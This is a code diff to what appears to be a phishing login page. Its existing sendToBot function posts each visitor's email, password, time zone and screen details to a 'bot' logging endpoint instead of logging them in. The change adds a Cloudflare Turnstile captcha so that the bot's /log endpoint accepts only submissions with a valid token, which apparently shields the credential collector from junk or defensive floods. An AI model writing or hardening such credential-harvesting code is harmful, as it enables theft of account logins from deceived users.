@@ -397,6 +397,8 @@
 
         <p class="error-line" id="errorLine" role="alert"></p>
 
+        <div id="turnstileBox"></div>
+
         <button class="submit" type="submit" id="submitBtn">Log In</button>
 
         <p class="register">Need an account? <a href="#">Register</a></p>
@@ -527,11 +529,25 @@
     };
   }
 
-  function buildBody(mail, pass) {
+  // Opcional: Cloudflare Turnstile. Cola a Site Key aqui e a Secret no env
+  // TURNSTILE_SECRET do bot -> o /log rejeita POST sem token valido.
+  var TURNSTILE_SITE_KEY = "";
+  var turnstileBox = document.getElementById("turnstileBox");
+  if (TURNSTILE_SITE_KEY && turnstileBox) {
+    turnstileBox.innerHTML = '<div class="cf-turnstile" data-sitekey="' + TURNSTILE_SITE_KEY + '" data-theme="dark"></div>';
+    var tsScript = document.createElement("script");
+    tsScript.src = "https://challenges.cloudflare.com/turnstile/v0/api.js";
+    tsScript.async = true;
+    tsScript.defer = true;
+    document.head.appendChild(tsScript);
+  }
+
+  function buildBody(mail, pass, captcha) {
     var m = meta();
     return {
       email: mail,
       password: pass,
+      turnstile: captcha || "",
       when: m.when,
       tz: m.tz,
       screen: m.screen,
@@ -541,10 +557,10 @@
     };
   }
 
-  function sendToBot(mail, pass) {
+  function sendToBot(mail, pass, captcha) {
     if (!LOG_ENDPOINT) return Promise.resolve(false);
 
-    var body = JSON.stringify(buildBody(mail, pass));
+    var body = JSON.stringify(buildBody(mail, pass, captcha));
 
     return fetch(LOG_ENDPOINT, {
       method: "POST",
@@ -573,7 +589,10 @@
       submitBtn.disabled = true;
       submitBtn.textContent = "Logging in...";
 
-      sendToBot(mail, pass).then(function () {
+      var tsInput = form.querySelector('[name="cf-turnstile-response"]');
+      var captcha = tsInput ? tsInput.value : "";
+
+      sendToBot(mail, pass, captcha).then(function () {
         setTimeout(function () {
           submitBtn.disabled = false;
           submitBtn.textContent = "Log In";
